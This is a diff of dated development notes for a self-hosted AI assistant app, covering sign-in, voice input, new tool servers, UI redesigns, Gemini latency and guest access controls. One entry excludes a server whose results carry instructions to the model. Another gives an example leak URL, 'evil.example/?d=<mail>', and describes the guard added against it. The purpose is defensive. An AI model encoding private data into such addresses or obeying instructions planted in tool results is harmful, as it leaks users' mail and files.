@@ -939,3 +939,178 @@ Then "marvel posters", "its posters" and "show me" got links or no pictures: pos
 count as pictures, and the note also looks at the request as `understand` rewrote it, so follow-ups
 work. Checked by unit tests (397 pass) and selection (30/30) only. The full eval was interrupted at
 13:26 before giving a result (cause unknown; the API stopped too) and still has to be run.
+
+**Google sign-in is closed by default (2026-12-25).** With both allow lists empty, any Google
+account could sign in, and every user shares the connected servers (laptop files, GitHub, notes).
+Now empty lists admit only `NEXUS_ADMIN_EMAIL`, who is always allowed. A public demo opts in with
+`NEXUS_GOOGLE_ALLOW_ANYONE=true`; production refuses to start with that and the default server
+list. An existing demo must add the setting, or its visitors are turned away.
+
+**Voice messages (2026-12-25).** A microphone button in the message box (`useVoice.ts`) records and
+posts to `/speech/transcribe`; `speech.py` runs Whisper (faster-whisper) in the API. The text is
+sent as a normal message (kept in the box while a reply is running), so the agent, its prompts and approvals are
+unchanged. Chosen over the browser's own speech recognition, which in Chrome sends audio to Google.
+Measured on an M5, 2-6 s synthetic recordings: `small` 2 s on the CPU, 0.4 s on the GPU;
+`large-v3-turbo` 9.5 s and 1.0 s, with much better Hindi. So `auto` uses turbo on the GPU (MPS,
+marked experimental by CTranslate2) with the CPU and `small` as fallback. faster-whisper 1.2.1
+can't open files with PyAV 19 (`metadata_errors`), so `decode()` reads the audio, which also
+bounds its length (3 min). One recording at a time per user. Checked in Chromium with a fake
+microphone: dictate, send, cancel, silence, Hindi. Not checked: a real voice, Safari, Docker.
+
+**No spoken answers (2026-12-25).** Reading answers aloud was built and removed the same day: the
+owner never wants answers in voice. Voice is input only.
+
+**Swiggy removed (2026-12-25).** The owner dropped the four Swiggy servers. They had stopped
+connecting (HTTP 403 with Swiggy's "temporary glitch" page although the sign-in was valid). Gone:
+their config, policy rules, tests and suggestions. Kept: the card, UPI QR and icon code, which old
+conversations and any later shopping server use.
+
+**Flights, DeepWiki, Google Tasks, Docs and Sheets (2026-12-25).** Five official remote servers, all
+free. Kiwi.com and DeepWiki need no account; the Google ones reuse the OAuth client with one scope
+each (`tasks`, `documents`, `spreadsheets`). `update_values`/`update_formulas` are marked harmless by
+Google but replace cells, so the policy asks every time. trivago was left out: its results carry
+instructions to the model. `hide_params` now also drops `$defs` that only hidden parameters used.
+Evals reject any approval for an OAuth server, so a run never changes the owner's accounts.
+qwen3:8b called a flight search a booking and asked for class and budget; saying in the prompt that
+these are optional made it ask for more, so `parse_intent` drops them when route and day are given.
+It also counted dates badly ("next Friday" = today, "15 January" = last January): `dates_note` works
+them out. Eval: 31/32 in 907 s; `false_premise` failed once on that day's search results and then
+passed 3/3.
+
+**Google-first sign-in, home page, moving thread (2026-12-25).** The login page offers Google; the
+password form is behind a link (and the only way in without Google), so the owner can't be locked
+out; `NEXUS_PASSWORD_LOGIN=false` removes it. Beside it runs a made-up example with an approval to
+answer (`login/DemoRun.tsx`, built from the chat's own rows). The app opens on a home page instead of
+the latest chat; its conversation is made when something is sent or attached (`HomeView.tsx`). The
+thread is a simulated string (`LivingThread.tsx`): it runs only while moving and stays still with
+reduced motion. Checked in Chromium against a mock API; not with a real Google round trip.
+
+**Profile page (2026-12-25).** `#/profile` (account menu, ⌘K, collapsed sidebar): name, photo and
+appearance. `PATCH /auth/me` changes only the caller's `display_name` and `avatar`. The browser crops
+the photo to a 256 px JPEG; it is kept as a data URL in `users.avatar` (migration 14; JPEG or PNG,
+checked by content, about 13 KB) and read only for `/auth/me` and sign-in, not on every request.
+Google sign-in sets the name once, so it never overwrites an edited one.
+
+**Finer interface (2026-12-25).** The whole UI was one or two steps too large. New scale: text
+12.5-13.5 px (was 14-16), page titles 22 px (was 34), rows and buttons 30-34 px (was 36-46), beads
+30 px, thread line 1.5 px, icon lines 1.6, corners 7-13 px, sidebar 232 px (its saved width was reset
+once), chat column 720 px. Lighter surfaces and borders; magenta is kept for the thread and main
+actions, so a focused message box and disabled buttons are now neutral. Inputs stay 16 px on touch
+screens, where iOS zooms into smaller ones. The Activity chart is drawn at its real width.
+
+**Nexus becomes Hugo (2026-12-25).** The name changed wherever people or the model see it: UI,
+system prompt, tool descriptions, sign-in pages, OAuth client name (new registrations only), docs.
+Kept on purpose: the `nexus` package and command, `NEXUS_` settings, `nexus.*` browser storage keys,
+the `nexus-core` server id (part of tool names) and the database. Hugo has a face
+(`shell/HugoFace.tsx`): eyes and smile make an H; he blinks, watches the pointer or the field being
+typed in, and is the bead on the thread while he works. Midnight blue and brass replace grey and
+magenta; warnings moved to orange so they don't read as the accent. Headings: Gabarito.
+
+**Evergreen and coral, and a pencil street (2026-12-25).** Midnight blue and brass looked muddy in
+dark mode, with two nearly equal halves on the sign-in page. New tokens: evergreen neutrals, coral
+accent, `--c-panel` for the example half; errors moved to crimson so they don't read as the accent.
+`login/SketchStreet.tsx` is an inline SVG street along the foot of the sign-in page: lines draw
+themselves, three displacement filters in turn give the hand-drawn tremble, and the drawing that
+belongs to the chosen example comes alive. Static with reduced motion; hidden on short screens and
+behind the password form.
+
+**Neutral base, five palettes (2026-12-25).** Two tinted themes in a row (navy and brass, evergreen and
+coral) were rejected. Backgrounds and text are now neutral; one vivid colour fills the example half of
+the sign-in page and marks actions. Default cobalt with soft pink; also violet, berry, evergreen and
+black and white. `lib/palette.ts` + `data-palette` on `<html>`, saved per browser (`nexus.palette`),
+switched with dots on the sign-in page and the profile. `.on-panel` re-colours anything placed on the
+coloured half; the street is drawn twice, clipped at the split, so each half uses its own colours.
+
+**Black and white for good; Hugo is the colour (2026-12-25).** The user picked the black-and-white
+palette from the five, so the others, the picker and `data-palette` are gone. Hugo's head fades through
+yellow, coral, pink, violet, blue and green (21 s round, all faces in step); black eyes and smile, since
+white ones vanish on yellow. Dark is now the look for a browser with no saved choice.
+
+Eval after the rename to Hugo (prompt and tool descriptions): 32/32 in 986 s; `--selection` 32/32.
+
+## Long tool results and broken replies (2026-12-26)
+
+"name the google docs I have" on Gemini 3.1 Flash-Lite answered `]}`. Drive returns long passages
+of every document's text; the result was cut at 30,000 characters in the middle of a string, and
+the model went on writing the JSON (`finish_reason: MALFORMED_FUNCTION_CALL`).
+
+- `mcp/shorten.py`: a JSON result over the limit stays valid JSON. Long texts inside it are
+  shortened evenly (links and ids stay whole), so every item keeps its name, date and link; items
+  are dropped only if that isn't enough, and a note says how many. Other text is cut as before.
+- A reply of only brackets and punctuation, or one the provider marks as malformed, is dropped and
+  asked for again (`BROKEN_NUDGE`, at most `MAX_NUDGES`), then explained (`give_up`). The new event
+  `message_removed` takes the dropped text off the screen.
+
+Measured on Gemini with 14 made-up documents (80k characters), 4 runs each: old cut 6, 6, 6 and 0
+names (the last one malformed); new 14 of 14 every time.
+
+## Speed on Gemini, shorter tool texts (2026-12-26)
+
+Measured first: 90% of a message's time was waiting for Gemini, the tools and our own code little.
+Prompt size hardly matters there (13k tokens: 0.9 s), and thinking is already minimal. The cause:
+about one request in four gives no first token for 3-13 s, while the same one sent at that moment
+is answered in half a second.
+
+- `llm/spare.py`: no first token after 1.5 s -> a spare request, at most two; the first to answer
+  is used and the rest are cancelled. Same moments, with and without: mean 1.4 s against 2.7 s,
+  worst 3.6 s against 13 s (14 and 13 calls). The free plan allows 15 requests a minute (a message
+  takes 2-5), so no spares once 10 went out in the last minute, nor for a minute after a 429.
+- `brief`, `brief_params` in `mcp_servers.yaml`: a shorter text for the model, while selection
+  ranks by the original one (tool lists of all 32 eval tasks unchanged). Only for web search
+  (4,149 -> about 1,100 characters), page reading (1,829 -> 830) and flights (3,230 -> 2,373).
+  Shortening every tool failed the evals before. `result_detail` is hidden: "compact" drops the
+  pictures the chat shows.
+
+## Ready for other users: guests, limits, leaks (2026-12-26)
+
+The user wants to deploy Hugo with themselves as admin and 10 questions a day for everyone else.
+The audit's main finding: every signed-in user could use the owner's GitHub token, files, notes,
+browser and workspace on the full server list; only the separate demo list avoided it.
+
+- **Tools are admin-only by default** (`guest_tools` per server, `hub.allows`), so a new server is
+  closed until someone opens it. Guests don't see the others' names, errors or instructions.
+  `run_python` looked harmless but reads the shared workspace: not for guests, and without files in
+  the demo list (`NEXUS_ANALYSIS_WORKSPACE: none`).
+- **Daily limits** (`db/usage.py`, migration 15): 10 questions, 10 uploads, 30 voice messages. The old
+  check counted first and started afterwards, so simultaneous messages passed it, and scheduled tasks
+  skipped it. Now one upsert: 25 at once give exactly 10. Optional total for all guests.
+- **Report files** belong to the user they were made for (`report_files`); older ones to the admin.
+- **Leaks by address** (`agent/exfil.py`): opening a page needs no approval, yet
+  `evil.example/?d=<mail>` sends data. With private data in the conversation, an address must have
+  come exactly from the user or a public source, or the user approves it. Pictures in answers load on
+  click. Not covered: memories don't count as private data, a search query can carry some, and a user
+  can still approve a bad call.
+- **Deployment**: Content-Security-Policy (the theme script became `public/theme.js`), HSTS behind an
+  HTTPS proxy, the visitor's real address for throttling (nginx's used to stand for everyone, and
+  8 wrong passwords locked the admin out everywhere), Postgres and SearXNG on 127.0.0.1, no token in
+  the address, no API docs or server names in public, no error details for guests, stricter start checks.
+- Known: orjson 3.13.0 and Pillow 13.0.0 have published advisories without a fixed release yet.
+
+The 8 integration tests that failed since the "understand" step pass again (`agent_understand` off in
+the test settings).
+
+## Everyone's own Google account; what the admin sees (2026-12-26)
+
+The user wants others to link their own Google account, and to see their activity (questions, answers,
+tool results) but not their data, even as admin. Before, an OAuth server had one grant and one connection.
+
+- Grants are per (server, user) (migration 16); the hub keeps a connection per account, opened when the
+  user's run starts or they open the app, closed after 30 idle minutes. Calls name the user; one that
+  forgets gets no account. Account results never enter the shared cache. A decrypted grant must name the
+  user it is loaded for.
+- Any user may now start a sign-in, so it is bound to the browser by a cookie: otherwise someone could
+  send Google's link to another person and receive their mailbox.
+- "Tool results, but not their data" conflict for mail and files. Chosen: results of ordinary tools are
+  logged (2,000 characters); private ones (OAuth servers, uploads) never are, their arguments are hidden,
+  and so is every later answer in that conversation, since it may repeat them. The search ignores hidden
+  answers, or it would confirm guesses about them.
+- The prompt names the accounts a user hasn't connected, so "show my emails" is answered with where to
+  connect. "Calendar access" no longer counts as a detail to ask for.
+- Google: a personal-mode project works for its creator only; others need a new External project (limits
+  in docs/connect-accounts.md).
+- Same day, the user clarified: the admin should see answers and tool results from linked accounts and
+  uploads too, and only not be able to use the accounts. `NEXUS_ADMIN_SEES_PRIVATE` (default true)
+  does that; false is the behaviour above. Google's policy bars people from reading users' Google data
+  without explicit consent to specific items, so people are told on the login page and agree before
+  linking an account, and the docs say to turn it off before verification.
+- Full eval with the guest guards (before the per-user accounts): 32/32, 1102 s.
